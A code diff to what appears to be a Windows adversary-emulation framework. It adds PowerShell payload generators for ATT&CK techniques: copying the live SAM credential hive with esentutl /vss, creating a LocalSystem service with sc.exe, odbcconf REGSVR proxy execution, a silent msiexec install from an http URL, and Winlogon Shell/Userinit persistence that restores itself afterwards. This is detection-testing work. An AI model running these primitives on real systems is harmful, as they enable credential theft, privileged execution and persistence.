@@ -1809,33 +1809,309 @@ def _winpeas_cleanup(params):
 
 def _esentutl_copy_execute(params):
     tag = params["tag"]
-    src, dst = _p(tag, "esent-src.edb"), _p(tag, "esent-ntds.dit")
+    # ntds.dit only exists on a domain controller. On a workstation the closest
+    # analogue is the live SAM hive: copy the real locked hive through VSS first,
+    # then fall back to a scratch ESE file so a refused SAM copy cannot be mistaken
+    # for "the payload never ran".
+    src, dst = r"C:\Windows\System32\config\SAM", _p(tag, "esent-sam.dit")
+    alt, altdst = _p(tag, "esent-src.edb"), _p(tag, "esent-ntds.dit")
     return (
         _h() +
         "$src = " + _q(src) + "\n"
         "$dst = " + _q(dst) + "\n"
+        "$alt = " + _q(alt) + "\n"
+        "$altdst = " + _q(altdst) + "\n"
         "$r = [ordered]@{ technique = 'esentutl_copy'; source = $src; dest = $dst }\n"
-        "New-Item -ItemType Directory -Force -Path (Split-Path $src) | Out-Null\n"
-        "if (Test-Path $dst) { Remove-Item -Force $dst -ErrorAction SilentlyContinue }\n"
-        "Set-Content -Path $src -Value ('logsim-esent-' + " + _q(tag) + ") -Encoding ASCII\n"
-        # ntds.dit only exists on a domain controller; the scratch .edb exercises the
-        # same esentutl /y /vss code path (and the analytic keys on the command line).
-        "try {\n"
-        "  & esentutl.exe /y /vss $src /d $dst 2>&1 | Out-Null\n"
-        "  $r.rc = $LASTEXITCODE\n"
-        "} catch { $r.exec_error = $_.Exception.Message }\n"
-        "Start-Sleep -Seconds 2\n"
-        "$r.copied = Test-Path $dst\n"
-        "if ($r.copied) { $r.bytes = (Get-Item $dst).Length; "
-        "$r.result = 'esentutl /y /vss copied a database file' }\n"
-        "elseif (-not $r.exec_error) { $r.exec_error = 'esentutl did not write the destination file' }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $dst) | Out-Null\n"
+        "foreach ($p in @($dst,$alt,$altdst)) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "if (Test-Path $src) {\n"
+        "  try {\n"
+        "    & esentutl.exe /y /vss $src /d $dst 2>&1 | Out-Null\n"
+        "    $r.rc = $LASTEXITCODE\n"
+        "  } catch { $r.exec_error = $_.Exception.Message }\n"
+        "  $r.copied = Test-Path $dst\n"
+        "  if ($r.copied) { $r.bytes = (Get-Item $dst).Length }\n"
+        "} else { $r.exec_error = 'SAM hive not found' }\n"
+        "if (-not $r.copied) {\n"
+        "  Set-Content -Path $alt -Value ('logsim-esent-' + " + _q(tag) + ") -Encoding ASCII\n"
+        "  try {\n"
+        "    & esentutl.exe /y /vss $alt /d $altdst 2>&1 | Out-Null\n"
+        "    $r.fallback_rc = $LASTEXITCODE\n"
+        "  } catch { $r.fallback_error = $_.Exception.Message }\n"
+        "  $r.fallback_copied = Test-Path $altdst\n"
+        "  if ($r.fallback_copied) { $r.fallback_bytes = (Get-Item $altdst).Length }\n"
+        "}\n"
+        "if ($r.copied) { $r.result = 'esentutl /y /vss copied the live SAM hive' }\n"
+        "elseif ($r.fallback_copied) { $r.result = 'esentutl /y /vss copied a scratch database (SAM copy refused)' }\n"
         "$r | ConvertTo-Json -Compress\n"
     )
 
 
 def _esentutl_cleanup(params):
-    return _rm_cleanup(lambda p: [_p(p["tag"], "esent-src.edb"),
+    return _rm_cleanup(lambda p: [_p(p["tag"], "esent-sam.dit"),
+                                  _p(p["tag"], "esent-src.edb"),
                                   _p(p["tag"], "esent-ntds.dit")])(params)
+
+
+def _sc_service_exec_execute(params):
+    tag = params["tag"]
+    svc = f"logsim-{tag}-svc"
+    bat, marker = _p(tag, "service.cmd"), _p(tag, "service.marker")
+    return (
+        _h() +
+        "$svc = " + _q(svc) + "\n"
+        "$bat = " + _q(bat) + "\n"
+        "$marker = " + _q(marker) + "\n"
+        "$cmd = Join-Path $env:SystemRoot 'System32\\cmd.exe'\n"
+        "$r = [ordered]@{ technique = 'sc_service_exec'; service = $svc; bat = $bat }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $bat) | Out-Null\n"
+        "if (Test-Path $marker) { Remove-Item -Force $marker -ErrorAction SilentlyContinue }\n"
+        "$body = \"@echo off`r`necho service-" + tag + ">\" + $marker + \"`r`n\"\n"
+        "Set-Content -Path $bat -Value $body -Encoding ASCII\n"
+        # Every path here is space-free, so sc can store the command unquoted.
+        # Start-Process gets the whole sc argument line verbatim; PowerShell 5.1's
+        # native-call quoting mangles embedded quotes in an & call.
+        "$bin = $cmd + ' /c ' + $bat\n"
+        "$r.binpath = $bin\n"
+        "try {\n"
+        "  $argLine = 'create ' + $svc + ' binPath= \"' + $bin + '\" start= demand obj= LocalSystem'\n"
+        "  $cp = Start-Process -FilePath 'sc.exe' -ArgumentList $argLine -PassThru "
+        "-WindowStyle Hidden -Wait -ErrorAction Stop\n"
+        "  $r.create_rc = $cp.ExitCode\n"
+        "} catch { $r.create_rc = -1; $r.exec_error = $_.Exception.Message }\n"
+        "$r.created = ((& sc.exe query $svc 2>&1 | Out-String) -notmatch 'FAILED 1060')\n"
+        "if ($r.created) {\n"
+        "  try {\n"
+        "    $p = Start-Process -FilePath 'sc.exe' -ArgumentList 'start',$svc "
+        "-PassThru -WindowStyle Hidden -ErrorAction Stop\n"
+        "    $r.start_pid = $p.Id\n"
+        "    $deadline = (Get-Date).AddSeconds(10)\n"
+        "    while (-not $p.HasExited -and (Get-Date) -lt $deadline) { Start-Sleep -Milliseconds 400 }\n"
+        "    if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue; "
+        "$r.start_timed_out = $true } else { $r.start_rc = $p.ExitCode }\n"
+        "  } catch { $r.start_error = $_.Exception.Message }\n"
+        "  Start-Sleep -Seconds 3\n"
+        "}\n"
+        "$r.marker_created = Test-Path $marker\n"
+        "& sc.exe stop $svc 2>&1 | Out-Null\n"
+        "& sc.exe delete $svc 2>&1 | Out-Null\n"
+        "Start-Sleep -Seconds 1\n"
+        "$r.deleted = ((& sc.exe query $svc 2>&1 | Out-String) -match 'FAILED 1060')\n"
+        "if ($r.marker_created) { $r.result = 'sc.exe created and started a service that ran a child' }\n"
+        "elseif ($r.created) { $r.result = 'sc.exe created a service (start did not produce the marker)' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _sc_service_exec_cleanup(params):
+    tag = params["tag"]
+    svc = f"logsim-{tag}-svc"
+    files = [_p(tag, "service.cmd"), _p(tag, "service.marker")]
+    return (
+        "& sc.exe stop " + _q(svc) + " 2>&1 | Out-Null\n"
+        "& sc.exe delete " + _q(svc) + " 2>&1 | Out-Null\n"
+        "foreach ($p in @(" + ",".join(_q(f) for f in files) + ")) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "@{ removed = $true } | ConvertTo-Json -Compress\n"
+    )
+
+
+def _sc_service_exec_judge(rc, out):
+    if not out:
+        return False, f"no result from payload (rc={rc})"
+    if out.get("marker_created"):
+        return True, ("sc.exe created and started a service that ran a child "
+                      f"({out.get('service')}, deleted={out.get('deleted')})")
+    if out.get("created"):
+        return True, (f"sc.exe created {out.get('service')} but start produced no marker "
+                      f"(create_rc={out.get('create_rc')}, start_rc={out.get('start_rc')}, "
+                      f"deleted={out.get('deleted')})")
+    return True, ("sc create attempted — blocked/failed "
+                  f"(create_rc={out.get('create_rc')}, "
+                  f"{(str(out.get('exec_error') or ''))[:80]})")
+
+
+def _odbcconf_regsvr_execute(params):
+    # odbcconf is a signed Microsoft binary; /a {REGSVR <dll>} calls the DLL's
+    # DllRegisterServer export. Register the already-registered Scripting Runtime
+    # (scrrun.dll) in place: idempotent, and unlike registering a copy it cannot
+    # repoint the system CLSIDs at a file we later delete.
+    dll = r"C:\Windows\System32\scrrun.dll"
+    return (
+        _h() +
+        "$dbc = Join-Path $env:SystemRoot 'System32\\odbcconf.exe'\n"
+        "$dll = " + _q(dll) + "\n"
+        "$r = [ordered]@{ technique = 'odbcconf_regsvr'; exe = $dbc; dll = $dll }\n"
+        "if (-not (Test-Path $dbc)) { $r.setup_error = 'odbcconf.exe not found'; "
+        "$r | ConvertTo-Json -Compress; return }\n"
+        "if (-not (Test-Path $dll)) { $r.setup_error = 'target COM DLL not found'; "
+        "$r | ConvertTo-Json -Compress; return }\n"
+        "try {\n"
+        "  $action = '{REGSVR ' + $dll + '}'\n"
+        # /s is required: without it odbcconf opens a modal error dialog and never
+        # returns in session 0 (observed 2026-12-03). /s exits in well under a second.
+        "  $o = & $dbc '/s' '/a' $action 2>&1 | Out-String\n"
+        "  $r.rc = $LASTEXITCODE; $r.invoked = $true\n"
+        "  $r.registered = ($LASTEXITCODE -eq 0)\n"
+        "  $r.output = (($o -replace \"`r?`n\", ' ').Trim())\n"
+        "} catch { $r.invoked = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.invoked) { $r.result = 'odbcconf invoked DllRegisterServer via REGSVR' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _odbcconf_regsvr_judge(rc, out):
+    if not out:
+        return False, f"no result from payload (rc={rc})"
+    if out.get("setup_error"):
+        return False, f"odbcconf setup gap: {out['setup_error']}"
+    if out.get("invoked"):
+        return True, f"odbcconf REGSVR invoked (rc={out.get('rc')})"
+    return True, ("odbcconf REGSVR attempted — blocked/failed "
+                  f"({(str(out.get('exec_error') or ''))[:100]})")
+
+
+def _msiexec_web_execute(params):
+    tag = params["tag"]
+    url = f"http://example.com/logsim-{tag}.msi"
+    return (
+        _h() +
+        "$msi = Join-Path $env:SystemRoot 'System32\\msiexec.exe'\n"
+        "$url = " + _q(url) + "\n"
+        "$r = [ordered]@{ technique = 'msiexec_web'; exe = $msi; url = $url }\n"
+        "if (-not (Test-Path $msi)) { $r.setup_error = 'msiexec.exe not found'; "
+        "$r | ConvertTo-Json -Compress; return }\n"
+        "try {\n"
+        "  $p = Start-Process -FilePath $msi -ArgumentList '/q','/i',$url,'/norestart' "
+        "-PassThru -WindowStyle Hidden -ErrorAction Stop\n"
+        "  $r.started = $true; $r.pid = $p.Id\n"
+        "  $deadline = (Get-Date).AddSeconds(15)\n"
+        "  while (-not $p.HasExited -and (Get-Date) -lt $deadline) { Start-Sleep -Milliseconds 500 }\n"
+        "  if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue; "
+        "$r.killed = $true } else { $r.rc = $p.ExitCode }\n"
+        "} catch { $r.started = $false; $r.exec_error = $_.Exception.Message }\n"
+        "if ($r.started) { $r.result = 'msiexec launched a remote install (/i http URL)' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _msiexec_web_judge(rc, out):
+    if not out:
+        return False, f"no result from payload (rc={rc})"
+    if out.get("setup_error"):
+        return False, f"msiexec setup gap: {out['setup_error']}"
+    if out.get("started"):
+        return True, f"msiexec /i http URL launched (rc={out.get('rc')})"
+    return True, ("msiexec remote install attempted — blocked/failed "
+                  f"({(str(out.get('exec_error') or ''))[:100]})")
+
+
+def _winlogon_shell_execute(params):
+    tag = params["tag"]
+    key = r"HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    m1, m2 = _p(tag, "winlogon-shell.marker"), _p(tag, "winlogon-userinit.marker")
+    prev = _p(tag, "winlogon.prev")
+    return (
+        _h() +
+        "$key = " + _q(key) + "\n"
+        "$m1 = " + _q(m1) + "\n"
+        "$m2 = " + _q(m2) + "\n"
+        "$prevfile = " + _q(prev) + "\n"
+        "$tag = " + _q(tag) + "\n"
+        "$cmd = Join-Path $env:SystemRoot 'System32\\cmd.exe'\n"
+        "$userinit = Join-Path $env:SystemRoot 'System32\\userinit.exe'\n"
+        "$r = [ordered]@{ technique = 'winlogon_shell'; key = $key; "
+        "shell_marker = $m1; userinit_marker = $m2 }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $prevfile) | Out-Null\n"
+        "foreach ($m in @($m1,$m2)) { if (Test-Path $m) { "
+        "Remove-Item -Force $m -ErrorAction SilentlyContinue } }\n"
+        "$shellCmd = 'explorer.exe, \"' + $cmd + '\" /c \"echo winlogon-shell-' + $tag + '>' + $m1 + '\"'\n"
+        "$userinitCmd = '\"' + $userinit + '\", \"' + $cmd + '\" /c \"echo winlogon-userinit-' + $tag + '>' + $m2 + '\"'\n"
+        "$r.shell_value = $shellCmd; $r.userinit_value = $userinitCmd\n"
+        "$prev = $null\n"
+        "try {\n"
+        "  $item = Get-Item -Path $key -ErrorAction Stop\n"
+        "  $prev = [ordered]@{}\n"
+        # DoNotExpandEnvironmentNames keeps a REG_EXPAND_SZ value byte-identical.
+        "  $opts = [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames\n"
+        "  $prev.shell = $item.GetValue('Shell', $null, $opts)\n"
+        "  $prev.userinit = $item.GetValue('Userinit', $null, $opts)\n"
+        "  $prev.shell_kind = 'String'; $prev.userinit_kind = 'String'\n"
+        "  try { $prev.shell_kind = $item.GetValueKind('Shell').ToString() } catch {}\n"
+        "  try { $prev.userinit_kind = $item.GetValueKind('Userinit').ToString() } catch {}\n"
+        "  if ($prev.shell_kind -eq 'Unknown') { $prev.shell_kind = 'String' }\n"
+        "  if ($prev.userinit_kind -eq 'Unknown') { $prev.userinit_kind = 'String' }\n"
+        "  ($prev | ConvertTo-Json -Compress) | Set-Content -Path $prevfile -Encoding UTF8\n"
+        "  Set-ItemProperty -Path $key -Name Shell -Value $shellCmd -Type String -ErrorAction Stop\n"
+        "  Set-ItemProperty -Path $key -Name Userinit -Value $userinitCmd -Type String -ErrorAction Stop\n"
+        "  $r.shell_set = $true; $r.userinit_set = $true\n"
+        "} catch { $r.exec_error = $_.Exception.Message }\n"
+        "Start-Sleep -Seconds 2\n"
+        "if ($r.shell_set) { $r.shell_readback = "
+        "((Get-ItemProperty -Path $key -Name Shell -ErrorAction SilentlyContinue).Shell "
+        "-like ('*winlogon-shell-' + $tag + '*')) }\n"
+        "if ($r.userinit_set) { $r.userinit_readback = "
+        "((Get-ItemProperty -Path $key -Name Userinit -ErrorAction SilentlyContinue).Userinit "
+        "-like ('*winlogon-userinit-' + $tag + '*')) }\n"
+        # Self-revert immediately: Winlogon runs at logon, so never leave a modified
+        # Shell/Userinit behind even for the few seconds before cleanup.
+        "if ($prev) {\n"
+        "  try {\n"
+        "    if ($null -eq $prev.shell) { Remove-ItemProperty -Path $key -Name Shell -ErrorAction SilentlyContinue }\n"
+        "    else { Set-ItemProperty -Path $key -Name Shell -Value $prev.shell "
+        "-Type $prev.shell_kind -ErrorAction Stop }\n"
+        "    if ($null -eq $prev.userinit) { Remove-ItemProperty -Path $key -Name Userinit -ErrorAction SilentlyContinue }\n"
+        "    else { Set-ItemProperty -Path $key -Name Userinit -Value $prev.userinit "
+        "-Type $prev.userinit_kind -ErrorAction Stop }\n"
+        "  } catch { $r.restore_error = $_.Exception.Message }\n"
+        "  $curShell = (Get-ItemProperty -Path $key -Name Shell -ErrorAction SilentlyContinue).Shell\n"
+        "  $curUser = (Get-ItemProperty -Path $key -Name Userinit -ErrorAction SilentlyContinue).Userinit\n"
+        "  $r.restored = (($curShell -eq $prev.shell) -and ($curUser -eq $prev.userinit))\n"
+        "}\n"
+        "if ($r.shell_set -or $r.userinit_set) { "
+        "$r.result = 'Winlogon Shell/Userinit pointed at a marker command, then restored' }\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _winlogon_shell_cleanup(params):
+    tag = params["tag"]
+    key = r"HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    prev = _p(tag, "winlogon.prev")
+    files = [_p(tag, "winlogon-shell.marker"), _p(tag, "winlogon-userinit.marker"),
+             prev]
+    return (
+        "$key = " + _q(key) + "\n"
+        "$prevfile = " + _q(prev) + "\n"
+        "if (Test-Path $prevfile) {\n"
+        "  try {\n"
+        "    $prev = Get-Content -Path $prevfile -Raw | ConvertFrom-Json\n"
+        "    if ($null -eq $prev.shell) { Remove-ItemProperty -Path $key -Name Shell -ErrorAction SilentlyContinue }\n"
+        "    else { Set-ItemProperty -Path $key -Name Shell -Value $prev.shell "
+        "-Type $prev.shell_kind -ErrorAction SilentlyContinue }\n"
+        "    if ($null -eq $prev.userinit) { Remove-ItemProperty -Path $key -Name Userinit -ErrorAction SilentlyContinue }\n"
+        "    else { Set-ItemProperty -Path $key -Name Userinit -Value $prev.userinit "
+        "-Type $prev.userinit_kind -ErrorAction SilentlyContinue }\n"
+        "  } catch {}\n"
+        "}\n"
+        "foreach ($p in @(" + ",".join(_q(f) for f in files) + ")) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "@{ removed = $true } | ConvertTo-Json -Compress\n"
+    )
+
+
+def _winlogon_shell_judge(rc, out):
+    if not out:
+        return False, f"no result from payload (rc={rc})"
+    if out.get("restore_error") or out.get("restored") is False:
+        return True, ("Winlogon Shell/Userinit modified but RESTORE FAILED "
+                      f"({str(out.get('restore_error') or 'value mismatch')[:120]})")
+    if out.get("shell_set") or out.get("userinit_set"):
+        return True, ("Winlogon Shell/Userinit pointed at a marker command, "
+                      f"then restored (restored={out.get('restored')})")
+    return True, ("Winlogon modification attempted — blocked/failed "
+                  f"({(str(out.get('exec_error') or ''))[:100]})")
 
 
 def _msdt_diag_execute(params):
@@ -1978,7 +2254,8 @@ ACTIVITY_PAYLOADS.update({
 
     # Tranche 4 -- credential access / indirect execution
     "esentutl_copy": {
-        "description": "esentutl /y /vss copies a database file (NTDS-dump path, T1003.003)",
+        "description": "esentutl /y /vss copies the live SAM hive through VSS, with a "
+                       "scratch ESE fallback (NTDS-dump path, T1003.003)",
         "execute": _esentutl_copy_execute, "cleanup": _esentutl_cleanup,
         "judge": _judge("esentutl /y /vss copy"), "needs": ("tag",)},
     "msdt_diag": {
@@ -1989,4 +2266,26 @@ ACTIVITY_PAYLOADS.update({
         "description": "pcalua.exe -a and forfiles /c both run a cmd child (indirect execution, T1202)",
         "execute": _pcalua_forfiles_execute, "cleanup": _pcalua_forfiles_cleanup,
         "judge": _judge("pcalua/forfiles indirect execution"), "needs": ("tag",)},
+
+    # Tranche 5 -- service execution / signed-binary proxy / logon persistence
+    "sc_service_exec": {
+        "description": "sc.exe creates and starts a LocalSystem service that runs a "
+                       "batch child, then stops and deletes it (T1543.003)",
+        "execute": _sc_service_exec_execute, "cleanup": _sc_service_exec_cleanup,
+        "judge": _sc_service_exec_judge, "needs": ("tag",)},
+    "odbcconf_regsvr": {
+        "description": "odbcconf /s /a {REGSVR ...} invokes DllRegisterServer via a "
+                       "signed Microsoft binary (T1218.008)",
+        "execute": _odbcconf_regsvr_execute, "cleanup": _noop_cleanup,
+        "judge": _odbcconf_regsvr_judge, "needs": ()},
+    "msiexec_web": {
+        "description": "msiexec /q /i <http URL> launches a remote install attempt "
+                       "(T1218.007)",
+        "execute": _msiexec_web_execute, "cleanup": _noop_cleanup,
+        "judge": _msiexec_web_judge, "needs": ("tag",)},
+    "winlogon_shell": {
+        "description": "Winlogon Shell/Userinit pointed at a marker command, then "
+                       "restored from a saved copy (T1547.004)",
+        "execute": _winlogon_shell_execute, "cleanup": _winlogon_shell_cleanup,
+        "judge": _winlogon_shell_judge, "needs": ("tag",)},
 })
